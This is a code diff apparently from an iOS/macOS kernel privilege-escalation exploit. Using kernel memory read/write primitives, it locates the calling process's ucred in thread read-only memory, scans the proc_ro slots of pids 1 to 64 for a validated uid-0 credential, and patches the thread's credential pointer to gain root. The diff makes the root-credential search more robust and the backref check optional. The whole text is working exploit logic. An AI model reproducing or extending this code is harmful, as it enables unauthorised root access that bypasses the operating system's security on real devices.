@@ -102,7 +102,7 @@ static NSString* RootHex(const uint8_t* bytes, size_t length) {
 //   +0x28 gid_t cr_groups[NGROUPS=16]
 //   +0x68 gid_t cr_rgid, cr_svgid
 //   +0x78 struct label *cr_label
-static BOOL RootValidateCred(uint64_t address, uid_t expectedUid, uint64_t* rwOut) {
+static BOOL RootValidateCred(uint64_t address, uid_t expectedUid, BOOL requireBackref, uint64_t* rwOut) {
     uint8_t b[0x80];
     if (!RootReadBytes(address, b, sizeof(b))) return NO;
     uint64_t ref = RootU64(b, 0x10);
@@ -114,16 +114,17 @@ static BOOL RootValidateCred(uint64_t address, uid_t expectedUid, uint64_t* rwOu
     memcpy(&ngroups, b + 0x24, sizeof(ngroups));
     if (ngroups > 16) return NO;
     uint64_t rw = RCDemoPointerForAccess(RootU64(b, 0x00));
-    if (!rw || !RCDemoKernelPointer(rw)) return NO;
+    if (rw && !RCDemoKernelPointer(rw)) rw = 0;
     uint64_t backref = 0;
-    if (!RootReadBytes(rw + 0x08, &backref, sizeof(backref)) || backref != address) return NO;
+    BOOL hasBackref = rw && RootReadBytes(rw + 0x08, &backref, sizeof(backref)) && backref == address;
+    if (requireBackref && !hasBackref) return NO;
     uint64_t label = RootU64(b, 0x78);
     if (label && !RCDemoKernelPointer(RCDemoPointerForAccess(label))) return NO;
     if (rwOut) *rwOut = rw;
     return YES;
 }
 
-static BOOL RootScanCredSlots(uint64_t base, size_t size, uid_t uid, uint64_t* credOut, uint32_t* slotOut, NSString** dump) {
+static BOOL RootScanCredSlots(uint64_t base, size_t size, uid_t uid, BOOL requireBackref, uint64_t* credOut, uint32_t* slotOut, NSString** dump) {
     uint8_t* bytes = malloc(size);
     if (!bytes) return NO;
     BOOL found = NO;
@@ -133,7 +134,7 @@ static BOOL RootScanCredSlots(uint64_t base, size_t size, uid_t uid, uint64_t* c
             uint64_t raw = RootU64(bytes, off);
             uint64_t candidate = RCDemoPointerForAccess(raw);
             if (!candidate || !RCDemoKernelPointer(candidate)) continue;
-            if (!RootValidateCred(candidate, uid, NULL)) continue;
+            if (!RootValidateCred(candidate, uid, requireBackref, NULL)) continue;
             if (credOut) *credOut = candidate;
             if (slotOut) *slotOut = (uint32_t)off;
             found = YES;
@@ -141,6 +142,27 @@ static BOOL RootScanCredSlots(uint64_t base, size_t size, uid_t uid, uint64_t* c
     }
     free(bytes);
     return found;
+}
+
+// The kernel's pid 0 proc is not linked into the pid hash, so pid 0 cannot be
+// resolved through RCDemoResolveProcByPID. Every user process rooted at uid 0
+// (launchd first) keeps its own root ucred in proc_ro, so walk the low pids
+// and return the first validated uid-0 credential. The first pass requires
+// the ucred_rw backref; the second pass accepts an early-boot credential that
+// has no backref (only reachable if no other root process is found).
+static BOOL RootFindRootCred(uint64_t* credOut, pid_t* pidOut, uint32_t* slotOut, BOOL requireBackref) {
+    for (pid_t pid = 1; pid <= 64; ++pid) {
+        uint64_t proc = 0, procRO = 0, cred = 0;
+        uint32_t slot = 0;
+        if (!RCDemoResolveProcByPID(pid, &proc)) continue;
+        if (!RCDemoReadPointer(proc + RCProcROOffset, &procRO) || !procRO) continue;
+        if (!RootScanCredSlots(procRO, 0x100, 0, requireBackref, &cred, &slot, NULL)) continue;
+        if (credOut) *credOut = cred;
+        if (pidOut) *pidOut = pid;
+        if (slotOut) *slotOut = slot;
+        return YES;
+    }
+    return NO;
 }
 
 static BOOL RootWriteWords(uint64_t address, const uint8_t* bytes, size_t size) {
@@ -207,7 +229,7 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       NSString* troDump = nil;
       uint64_t ownCred = 0;
       uint32_t ownSlot = 0;
-      if (!RootScanCredSlots(threadRO, 0x180, uid, &ownCred, &ownSlot, &troDump)) {
+      if (!RootScanCredSlots(threadRO, 0x180, uid, YES, &ownCred, &ownSlot, &troDump)) {
           emit([NSString stringWithFormat:@"no ucred in threadRO; dump=%@", troDump ?: @"unreadable"]);
           krw_deinit();
           finish(NO);
@@ -215,30 +237,22 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       }
       emit([NSString stringWithFormat:@"own cred=%#llx slot=%#x rw=ok tro[0..0xbf]=%@", ownCred, ownSlot, troDump ?: @""]);
 
-      uint64_t kernelProc = 0;
-      if (!RCDemoResolveProcByPID(0, &kernelProc)) {
-          emit(@"kernel_proc resolution failed");
-          krw_deinit();
-          finish(NO);
-          return;
-      }
-      uint64_t kernelProcRO = 0;
-      if (!RCDemoReadPointer(kernelProc + RCProcROOffset, &kernelProcRO) || !kernelProcRO) {
-          emit(@"kernel_proc_ro resolution failed");
-          krw_deinit();
-          finish(NO);
-          return;
-      }
       uint64_t rootCred = 0;
       uint32_t rootSlot = 0;
-      NSString* kpDump = nil;
-      if (!RootScanCredSlots(kernelProcRO, 0x100, 0, &rootCred, &rootSlot, &kpDump)) {
-          emit([NSString stringWithFormat:@"root ucred not found in kernel_proc_ro; dump=%@", kpDump ?: @"unreadable"]);
+      pid_t rootPid = 0;
+      BOOL haveRoot = RootFindRootCred(&rootCred, &rootPid, &rootSlot, YES);
+      if (haveRoot) {
+          emit([NSString stringWithFormat:@"root cred=%#llx pid=%d slot=%#x backref=ok", rootCred, rootPid, rootSlot]);
+      } else {
+          haveRoot = RootFindRootCred(&rootCred, &rootPid, &rootSlot, NO);
+          if (haveRoot) emit([NSString stringWithFormat:@"root cred=%#llx pid=%d slot=%#x backref=absent", rootCred, rootPid, rootSlot]);
+      }
+      if (!haveRoot) {
+          emit(@"root ucred not found in any proc_ro (pid 1..64)");
           krw_deinit();
           finish(NO);
           return;
       }
-      emit([NSString stringWithFormat:@"root cred=%#llx slot=%#x", rootCred, rootSlot]);
 
       // Find the t_ro pointer slot inside struct thread and prove it matches threadRO.
       uint64_t t_roSlotAddr = 0;
@@ -292,7 +306,7 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       NSUInteger patched = 0;
       for (size_t off = 0; off + 8 <= troSize; off += 8) {
           uint64_t candidate = RCDemoPointerForAccess(RootU64(troCopy, off));
-          if (candidate == ownCred || (candidate && RootValidateCred(candidate, uid, NULL))) {
+          if (candidate == ownCred) {
               memcpy(troCopy + off, &rootCred, sizeof(rootCred));
               ++patched;
           }
